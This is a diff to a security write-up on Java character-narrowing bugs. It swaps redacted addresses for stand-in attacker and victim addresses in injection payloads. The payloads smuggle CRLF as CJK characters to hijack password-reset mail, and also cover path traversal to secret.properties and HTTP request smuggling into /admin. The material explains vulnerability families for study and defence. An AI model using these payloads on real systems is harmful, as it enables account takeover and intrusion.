@@ -388,7 +388,7 @@ byte b = (byte) ch;           // 16-bit char silently narrowed
 Smuggle CRLF as `瘍瘊`:
 
 ```
-<EMAIL-REDACTED>瘍瘊Subject: Password reset code瘍瘊To: <EMAIL-REDACTED>瘍瘊瘍瘊Your code is 1234
+hacker@evil.com瘍瘊Subject: Password reset code瘍瘊To: target@victim.com瘍瘊瘍瘊Your code is 1234
 ```
 
 | View | What it parses |
@@ -510,7 +510,7 @@ Already demonstrated in 5.5 above. Payload `阮严灵丰丰甲来` ->
 ### Jakarta Mail CVE-2025-57733 — Jira-style mail hijack (Family A)
 
 ```
-to=<EMAIL-REDACTED>瘍瘊Subject: Reset code瘍瘊To: <EMAIL-REDACTED>瘍瘊瘍瘊Your code is 1234
+to=victim@org.com瘍瘊Subject: Reset code瘍瘊To: attacker@evil.com瘍瘊瘍瘊Your code is 1234
 ```
 
 The mail leaves the company SMTP server with valid SPF / DKIM / DMARC, but
@@ -710,7 +710,7 @@ Content-Disposition: form-data; name*="㹣౬ᙡ⑳⑳.module.classLoader..."
 GET /resources/阮严灵丰丰甲来/secret.properties                    # → ../%u002e
 
 # Angus Mail / Jira mail hijack
-From: <EMAIL-REDACTED>瘍瘊Subject: Reset瘍瘊To: <EMAIL-REDACTED>瘍瘊瘍瘊Your code is 1234
+From: hacker@evil.com瘍瘊Subject: Reset瘍瘊To: victim@org.com瘍瘊瘍瘊Your code is 1234
 
 # Apache HttpClient ≤4.5.9 smuggling
 X-Auth-Token: 1瘍瘊POST /admin HTTP/1.1\r\nHost: internal\r\nContent-Length: 0\r\n\r\nGET /public HTTP/1.1
